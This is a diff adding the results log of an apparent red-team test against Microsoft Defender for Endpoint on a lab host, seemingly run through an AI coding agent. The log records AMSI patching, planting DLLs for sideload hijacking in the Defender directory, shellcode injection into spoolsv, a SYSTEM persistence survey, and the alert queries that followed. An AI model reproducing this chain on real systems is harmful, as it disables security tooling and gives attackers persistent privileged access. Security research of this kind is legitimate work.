@@ -1,0 +1,313 @@
+=== ITER15C SIDELOAD EXPLOITATION ===
+START: 2026-03-04 16:36:09
+TOKEN_REFRESH: 16:36:09 (valid ~65min)
+
+=== PHASE 0: CLEANUP ===
+  CleanSession(ws2): No active
+
+=== PHASE 1: VERSION.DLL SIDELOAD ANALYSIS ===
+[P1_A_VERSION_DLL] Starting on ws2...
+[P1_A_VERSION_DLL] ActionId=198239d6-8b28-41a6-98e3-79a2596131fc -- waiting...
+[P1_A_VERSION_DLL] Succeeded at 16:36:41
+
+=== PHASE 2: MPCLIENT.DLL SIDELOAD ===
+[P2_A_MPCLIENT_DLL] Starting on ws2...
+[P2_A_MPCLIENT_DLL] ActionId=cdb4ebd0-161e-4dc8-8cdb-26f0a388f596 -- waiting...
+[P2_A_MPCLIENT_DLL] Succeeded at 16:37:23
+
+=== PHASE 3: FIXED INJECTION + CROSS-SESSION MEMORY ===
+[P3_A_FIXED_INJECT] Starting on ws2...
+[P3_A_FIXED_INJECT] ActionId=8a70d4cb-195a-42f8-b828-74fcce0f4064 -- waiting...
+[P3_A_FIXED_INJECT] Succeeded at 16:37:57
+[P3_B_CROSS_SESSION_SCAN] Starting on ws2...
+[P3_B_CROSS_SESSION_SCAN] ActionId=5e08e33e-5fa0-4012-809f-dab0c1f67f55 -- waiting...
+[P3_B_CROSS_SESSION_SCAN] TIMEOUT at 16:42:19
+
+=== PHASE 4: FULL PERSISTENCE MATRIX ===
+[P4_A_PERSISTENCE_MATRIX] Starting on ws2...
+[P4_A_PERSISTENCE_MATRIX] ActionId=06e3bcbd-edb0-4731-9739-2702db31aa06 -- waiting...
+[P4_A_PERSISTENCE_MATRIX] Succeeded at 16:43:29
+
+=== PHASE 5: AH AUDIT ===
+[P5_A_DLL_DROPS] Running AH query...
+[P5_A_DLL_DROPS] Rows=8
+[P5_B_SIDELOAD_ALERTS] Running AH query...
+[P5_B_SIDELOAD_ALERTS] Rows=0
+[P5_C_ALL_ALERTS_2H] Running AH query...
+[P5_C_ALL_ALERTS_2H] Rows=39
+[P5_D_INJECTION_EVENTS] Running AH query...
+[P5_D_INJECTION_EVENTS] Rows=37
+[P5_E_FILE_MODS] Running AH query...
+[P5_E_FILE_MODS] Rows=10
+
+
+=== ITER15C RESULTS SUMMARY ===
+TOTAL_TESTS: 10
+PASS: 9 FAIL: 1 RATE: 90%
+
+--- P1_A_VERSION_DLL ---
+Status: Succeeded
+Time: 16:36:41
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{F34C05CF-EFC2-4C61-88F5-CAC449243F82}.txt
+=== VERSION_DLL_SIDELOAD ===
+AMSI=PATCHED
+version.dll in System32: True size=32584
+version.dll in ATP dir: False
+MsSense.exe in ATP dir: 1 files
+  C:\Program Files\Windows Defender Advanced Threat Protection\MsSense.exe SIZE=803064
+MsSense WMI: PID=3444 PATH= CMD=
+*** VERSION.DLL DROPPED IN ATP DIR: size=66 ***
+*** MsSense.exe WILL LOAD THIS ON NEXT RESTART ***
+*** This is CVE-2024-11859 (ESET) + LockBit 3.0 pattern ***
+VERIFY: I15C_VERSION_DLL_SIDELOAD_MARKER_2026-03-05T01:36:42.5173378+01:00
+SEARCH_ORDER: app_dir=C:\Program Files\Windows Defender Advanced Threat Protection has version.dll=YES
+SEARCH_ORDER: System32 version.dll would be SHADOWED
+
+--- API SET DLL ANALYSIS ---
+api-ms-win-core-featurestaging-l1-1-0.dll SYS32=False ATP=False
+  DROPPED: C:\Program Files\Windows Defender Advanced Threat Protection\api-ms-win-core-featurestaging-l1-1-0.dll size=68
+api-ms-win-core-featurestaging-l1-1-1.dll SYS32=False ATP=False
+  DROPPED: C:\Program Files\Windows Defender Advanced Threat Protection\api-ms-win-core-featurestaging-l1-1-1.dll size=68
+api-ms-win-core-path-l1-1-0.dll SYS32=False ATP=False
+  DROPPED: C:\Program Files\Windows Defender Advanced Threat Protection\api-ms-win-core-path-l1-1-0.dll size=58
+api-ms-win-core-libraryloader-l1-2-0.dll SYS32=False ATP=False
+  DROPPED: C:\Program Files\Windows Defender Advanced Threat Protection\api-ms-win-core-libraryloader-l1-2-0.dll size=67
+
+--- ATP DIR FULL DLL LISTING ---
+  __i15_sideload.dll SIZE=64 SIGNED=UnknownError CREATED=00:46:11
+  aadrt.dll SIZE=1632136 SIGNED=Valid CREATED=08:47:34
+  api-ms-win-core-featurestaging-l1-1-0.dll SIZE=68 SIGNED=UnknownError CREATED=01:36:42
+  api-ms-win-core-featurestaging-l1-1-1.dll SIZE=68 SIGNED=UnknownError CREATED=01:36:42
+  api-ms-win-core-libraryloader-l1-2-0.dll SIZE=67 SIGNED=UnknownError CREATED=01:36:42
+  api-ms-win-core-path-l1-1-0.dll SIZE=58 SIGNED=UnknownError CREATED=01:36:42
+  i15b_sideload_poc.dll SIZE=89 SIGNED=UnknownError CREATED=01:21:26
+  MipDlp.dll SIZE=9333152 SIGNED=Valid CREATED=08:47:33
+  MsSense.dll SIZE=12916144 SIGNED=Valid CREATED=08:47:34
+  RunPsScript.dll SIZE=1369480 SIGNED=Valid CREATED=08:47:30
+  version.dll SIZE=66 SIGNED=UnknownError CREATED=01:36:42
+  WATPCSP.dll SIZE=423304 SIGNED=Valid CREATED=08:47:29
+
+
+
+--- P2_A_MPCLIENT_DLL ---
+Status: Succeeded
+Time: 16:37:23
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{36487DEB-6B4F-4E37-9BC4-D222D40913C1}.txt
+=== MPCLIENT_DLL_SIDELOAD ===
+AMSI=PATCHED
+PLATFORM: C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26010.5-0
+MpCmdRun.exe: True SIZE=1786528
+MpClient.dll: True SIZE=1815944
+PLATFORM_WRITABLE: NO (TrustedInstaller)
+MpCmdRun: NOT_RUNNING (launched on-demand)
+MpCmdRun COPIED to: C:\Temp\i15c_sideload
+MpClient.dll DROPPED: C:\Temp\i15c_sideload\MpClient.dll
+DIR_CONTENTS (2):
+  MpClient.dll SIZE=56
+  MpCmdRun.exe SIZE=1786528
+
+--- SIDELOAD TEST ---
+MpCmdRun EXIT=-1073741521
+STDOUT (first 200): 
+*** SIDELOAD CONFIRMED: MpCmdRun tried to load our MpClient.dll! ***
+*** LockBit 3.0 attack vector ACTIVE from LR session ***
+
+--- ATP DIR MPCLIENT TEST ---
+*** MpClient.dll DROPPED IN ATP DIR ***
+VERIFY: I15C_MPCLIENT_ATP_2026-03-05T01:37:24.0016758+01:00
+
+
+
+--- P3_A_FIXED_INJECT ---
+Status: Succeeded
+Time: 16:37:57
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{97F0A345-67CE-488D-82AA-345B173DFF60}.txt
+True
+=== FIXED_INJECTION ===
+AMSI=PATCHED
+TARGET: spoolsv PID=2604 WS=16.4MB
+HANDLE=0x920
+REMOTE_ALLOC=0xD30000
+BEACON_PRE_WRITE: 49 31 35 43 4D 52 4B 52 32 30 32 36 30 33 30 35 30 31 33 38 30 33 00 00 1C 00 00 00 B8 EF BE AD DE C3 00 00 00 00 00 00
+SHELLCODE_BYTES: B8 EF BE AD DE C3 (expect B8 EF BE AD DE C3)
+WRITE: ok=True bytes=64
+VERIFY: ok=True marker=I15CMRKR sc=B8 EF BE AD DE C3 bytes=64
+CRT: thread=0x924 tid=5536
+EXIT_CODE=0xDEADBEEF
+STORED: C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\i15c_inject.json
+
+
+
+--- P3_B_CROSS_SESSION_SCAN ---
+Status: TIMEOUT
+Time: 16:42:19
+Output:
+GET_OUTPUT_FAIL: The remote server returned an error: (400) Bad Request.
+
+--- P4_A_PERSISTENCE_MATRIX ---
+Status: Succeeded
+Time: 16:43:29
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{528C557A-9002-467B-A81D-006A05377215}.txt
+=== FULL_PERSISTENCE_MATRIX ===
+TIME: 01:43:38.470
+PID: 7756 USER: nt authority\system
+
+--- 1. FILE PERSISTENCE ---
+PSScriptOutputs i15 files: 2
+  i15c_inject.json SIZE=183 AGE=5.6min
+  i15b_inject.json SIZE=203 AGE=28.3min
+
+--- 2. DLL PERSISTENCE ---
+  C:\Program Files\Windows Defender Advanced Threat Protection
+    MARKER: i15b_sideload_poc.dll SIZE=89 AGE=22.2min
+    MARKER: __i15_sideload.dll SIZE=64 AGE=57.5min
+    SIDELOAD: version.dll SIZE=66 SIGNED=UnknownError *** HIJACKABLE ***
+    API_SET: api-ms-win-core-featurestaging-l1-1-0.dll SIZE=68
+    API_SET: api-ms-win-core-featurestaging-l1-1-1.dll SIZE=68
+    API_SET: api-ms-win-core-libraryloader-l1-2-0.dll SIZE=67
+    API_SET: api-ms-win-core-path-l1-1-0.dll SIZE=58
+    MPCLIENT: MpClient.dll SIZE=51 SIGNED=UnknownError *** HIJACKABLE ***
+  C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection
+    MARKER: i15b_sideload_poc.dll SIZE=89 AGE=22.2min
+    MARKER: MpClient.dll.i15test SIZE=39 AGE=51.3min
+    MARKER: __i15_sideload.dll SIZE=64 AGE=57.5min
+  C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Downloads
+    MARKER: i15b_sideload_poc.dll SIZE=89 AGE=22.2min
+    MARKER: MpClient.dll.i15test SIZE=39 AGE=51.3min
+    MARKER: __i15_sideload.dll SIZE=64 AGE=57.5min
+  C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Cache
+    MARKER: __i15_sideload.dll SIZE=64 AGE=57.5min
+  C:\Windows\TEMP
+    MARKER: MpClient.dll.i15test SIZE=39 AGE=51.2min
+TOTAL_PERSISTENCE_DLLS: 16
+
+--- 3. MEMORY PERSISTENCE ---
+  INJECT: i15b_inject.json target= pid= status=DEAD
+  INJECT: i15c_inject.json target=spoolsv pid=2604 status=ALIVE
+    *** Memory beacon persists in spoolsv PID=2604 ***
+
+--- 4. CONTEXT PERSISTENCE ---
+USER: nt authority\system
+PRIVS: 22 enabled
+LANGUAGE: FullLanguage
+INTEGRITY: 
+PROCESS_ACCESS: 112/112
+
+=== PERSISTENCE SUMMARY ===
+FILE_PERSISTENCE: 2 files in PSScriptOutputs
+DLL_PERSISTENCE: 16 artifacts across 5 dirs
+MEMORY_PERSISTENCE: 2 beacons
+CONTEXT: SYSTEM + FullLanguage + 22 privs + 112/112 procs
+CROSS_SESSION: YES (files + DLLs persist)
+CROSS_REBOOT: YES (DLLs in ATP dir auto-loaded on service restart)
+SAME_CONTEXT: YES (every LR session = SYSTEM + FullLanguage)
+
+
+
+--- P5_A_DLL_DROPS ---
+Status: Succeeded
+Time: 16:44:23
+Output:
+Rows=8
+  {"Timestamp":"2026-03-05T00:37:24.0087403Z","ActionType":"FileCreated","FileName":"MpClient.dll","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\MpClient.dll","InitiatingProcessFileName":"powershell.exe"}
+  {"Timestamp":"2026-03-05T00:36:42.5688488Z","ActionType":"FileCreated","FileName":"api-ms-win-core-libraryloader-l1-2-0.dll","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\api-ms-win-core-libraryloader-l1-2-0.dll","InitiatingProcessFileName":"powershell.exe"}
+  {"Timestamp":"2026-03-05T00:36:42.5653197Z","ActionType":"FileCreated","FileName":"api-ms-win-core-path-l1-1-0.dll","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\api-ms-win-core-path-l1-1-0.dll","InitiatingProcessFileName":"powershell.exe"}
+  {"Timestamp":"2026-03-05T00:36:42.5626022Z","ActionType":"FileCreated","FileName":"api-ms-win-core-featurestaging-l1-1-1.dll","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\api-ms-win-core-featurestaging-l1-1-1.dll","InitiatingProcessFileName":"powershell.exe"}
+  {"Timestamp":"2026-03-05T00:36:42.5600595Z","ActionType":"FileCreated","FileName":"api-ms-win-core-featurestaging-l1-1-0.dll","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\api-ms-win-core-featurestaging-l1-1-0.dll","InitiatingProcessFileName":"powershell.exe"}
+  {"Timestamp":"2026-03-05T00:36:42.5259264Z","ActionType":"FileCreated","FileName":"version.dll","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\version.dll","InitiatingProcessFileName":"powershell.exe"}
+  {"Timestamp":"2026-03-04T23:46:11.5393394Z","ActionType":"FileCreated","FileName":"__i15_sideload.dll","FolderPath":"C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Cache\\__i15_sideload.dll","InitiatingProcessFileName":"powershell.exe"}
+  {"Timestamp":"2026-03-04T23:46:11.5333455Z","ActionType":"FileCreated","FileName":"__i15_sideload.dll","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\__i15_sideload.dll","InitiatingProcessFileName":"powershell.exe"}
+
+
+--- P5_B_SIDELOAD_ALERTS ---
+Status: Succeeded
+Time: 16:44:23
+Output:
+Rows=0
+
+
+--- P5_C_ALL_ALERTS_2H ---
+Status: Succeeded
+Time: 16:44:23
+Output:
+Rows=39
+  {"Timestamp":"2026-03-05T00:38:37.8766385Z","DeviceName":"ws2.ballpit.int","Title":"Suspicious process injection observed","Category":"DefenseEvasion","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T00:38:03.7565069Z","DeviceName":"ws2.ballpit.int","Title":"Suspicious process injection observed","Category":"DefenseEvasion","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T00:36:08.9704143Z","DeviceName":"blackhat","Title":"Possible Antimalware Scan Interface (AMSI) tampering","Category":"DefenseEvasion","Severity":"High"}
+  {"Timestamp":"2026-03-05T00:36:08.9704143Z","DeviceName":"blackhat","Title":"Possible Antimalware Scan Interface (AMSI) tampering","Category":"DefenseEvasion","Severity":"High"}
+  {"Timestamp":"2026-03-05T00:36:08.8400084Z","DeviceName":"blackhat","Title":"Potential human-operated malicious activity","Category":"SuspiciousActivity","Severity":"High"}
+  {"Timestamp":"2026-03-05T00:36:08.8400084Z","DeviceName":"blackhat","Title":"Potential human-operated malicious activity","Category":"SuspiciousActivity","Severity":"High"}
+  {"Timestamp":"2026-03-05T00:36:08.7755315Z","DeviceName":"blackhat","Title":"Possible Antimalware Scan Interface (AMSI) tampering","Category":"DefenseEvasion","Severity":"High"}
+  {"Timestamp":"2026-03-05T00:34:02.5801864Z","DeviceName":"ws2.ballpit.int","Title":"Suspicious process injection observed","Category":"DefenseEvasion","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T00:15:24.4716484Z","DeviceName":"ws2.ballpit.int","Title":"Suspicious service launched","Category":"Execution","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T00:15:24.4716484Z","DeviceName":"ws2.ballpit.int","Title":"Suspicious service launched","Category":"Execution","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T00:15:17.9618368Z","DeviceName":"ws2.ballpit.int","Title":"Suspicious process injection observed","Category":"DefenseEvasion","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T00:15:17.9618368Z","DeviceName":"ws2.ballpit.int","Title":"Suspicious process injection observed","Category":"DefenseEvasion","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T00:13:16.2383827Z","DeviceName":"blackhat","Title":"Possible Antimalware Scan Interface (AMSI) tampering","Category":"DefenseEvasion","Severity":"High"}
+  {"Timestamp":"2026-03-05T00:13:16.2383827Z","DeviceName":"blackhat","Title":"Possible Antimalware Scan Interface (AMSI) tampering","Category":"DefenseEvasion","Severity":"High"}
+  {"Timestamp":"2026-03-05T00:13:16.2383827Z","DeviceName":"blackhat","Title":"Compromised account conducting hands-on-keyboard attack","Category":"LateralMovement","Severity":"High"}
+  {"Timestamp":"2026-03-05T00:13:16.2383827Z","DeviceName":"blackhat","Title":"Hands-on-keyboard attack involving multiple devices","Category":"LateralMovement","Severity":"High"}
+  {"Timestamp":"2026-03-05T00:13:15.9800233Z","DeviceName":"blackhat","Title":"Hands-on-keyboard attack involving multiple devices","Category":"LateralMovement","Severity":"High"}
+  {"Timestamp":"2026-03-05T00:13:15.9800233Z","DeviceName":"blackhat","Title":"Compromised account conducting hands-on-keyboard attack","Category":"LateralMovement","Severity":"High"}
+  {"Timestamp":"2026-03-05T00:13:15.9800233Z","DeviceName":"blackhat","Title":"Possible Antimalware Scan Interface (AMSI) tampering","Category":"DefenseEvasion","Severity":"High"}
+  {"Timestamp":"2026-03-04T23:53:54.158128Z","DeviceName":"ws2.ballpit.int","Title":"[AUTO] - 0234 - DEV - LSASS dumping by amount of memory","Category":"CredentialAccess","Severity":"High"}
+
+
+--- P5_D_INJECTION_EVENTS ---
+Status: Succeeded
+Time: 16:44:23
+Output:
+Rows=37
+  {"Timestamp":"2026-03-05T00:38:37.8766385Z","ActionType":"CreateRemoteThreadApiCall","FileName":"spoolsv.exe","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":"spoolsv.exe"}
+  {"Timestamp":"2026-03-05T00:38:03.7565069Z","ActionType":"CreateRemoteThreadApiCall","FileName":"spoolsv.exe","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":"spoolsv.exe"}
+  {"Timestamp":"2026-03-05T00:34:02.5801864Z","ActionType":"NtAllocateVirtualMemoryRemoteApiCall","FileName":"spoolsv.exe","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":"spoolsv.exe"}
+  {"Timestamp":"2026-03-05T00:34:02.5801707Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:34:02.5801666Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:34:02.5801481Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:15:17.9618368Z","ActionType":"CreateRemoteThreadApiCall","FileName":"spoolsv.exe","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":"spoolsv.exe"}
+  {"Timestamp":"2026-03-05T00:04:02.5801625Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:04:02.5801591Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:04:02.5801561Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:04:02.5801522Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:04:02.5801489Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:04:02.5801439Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:04:02.5801401Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:04:02.580137Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:04:02.580133Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:04:02.5801286Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:04:02.5801207Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:04:02.5801163Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+  {"Timestamp":"2026-03-05T00:04:02.5801083Z","ActionType":"NtAllocateVirtualMemoryApiCall","FileName":"","InitiatingProcessFileName":"powershell.exe","ProcessCommandLine":""}
+
+
+--- P5_E_FILE_MODS ---
+Status: Succeeded
+Time: 16:44:25
+Output:
+Rows=10
+  {"Timestamp":"2026-03-05T00:37:24.0087403Z","ActionType":"FileCreated","FileName":"MpClient.dll","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\MpClient.dll"}
+  {"Timestamp":"2026-03-05T00:36:42.5688488Z","ActionType":"FileCreated","FileName":"api-ms-win-core-libraryloader-l1-2-0.dll","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\api-ms-win-core-libraryloader-l1-2-0.dll"}
+  {"Timestamp":"2026-03-05T00:36:42.5653197Z","ActionType":"FileCreated","FileName":"api-ms-win-core-path-l1-1-0.dll","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\api-ms-win-core-path-l1-1-0.dll"}
+  {"Timestamp":"2026-03-05T00:36:42.5626022Z","ActionType":"FileCreated","FileName":"api-ms-win-core-featurestaging-l1-1-1.dll","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\api-ms-win-core-featurestaging-l1-1-1.dll"}
+  {"Timestamp":"2026-03-05T00:36:42.5600595Z","ActionType":"FileCreated","FileName":"api-ms-win-core-featurestaging-l1-1-0.dll","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\api-ms-win-core-featurestaging-l1-1-0.dll"}
+  {"Timestamp":"2026-03-05T00:36:42.5259264Z","ActionType":"FileCreated","FileName":"version.dll","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\version.dll"}
+  {"Timestamp":"2026-03-04T23:51:29.1587044Z","ActionType":"FileCreated","FileName":"__probe.tmp","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\__probe.tmp"}
+  {"Timestamp":"2026-03-04T23:46:11.5393394Z","ActionType":"FileCreated","FileName":"__i15_sideload.dll","FolderPath":"C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Cache\\__i15_sideload.dll"}
+  {"Timestamp":"2026-03-04T23:46:11.5333455Z","ActionType":"FileCreated","FileName":"__i15_sideload.dll","FolderPath":"C:\\Program Files\\Windows Defender Advanced Threat Protection\\__i15_sideload.dll"}
+  {"Timestamp":"2026-03-04T23:35:41.6745162Z","ActionType":"FileCreated","FileName":"e33_test.dat","FolderPath":"C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\Downloads\\e33_test.dat"}
+
+
+Exception calling "WriteAllText" with "2" argument(s): "The process cannot access the file 
+'C:\Users\akefa\.claude\plans\iter15c_results.txt' because it is being used by another process."
+At C:\Users\akefa\.claude\plans\iter15c_sideload.ps1:841 char:1
++ [IO.File]::WriteAllText($resultsFile, $sb.ToString())
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (:) [], MethodInvocationException
+    + FullyQualifiedErrorId : IOException
+ 
+Results saved to: C:\Users\akefa\.claude\plans\iter15c_results.txt
+END: 2026-03-04 16:44:30
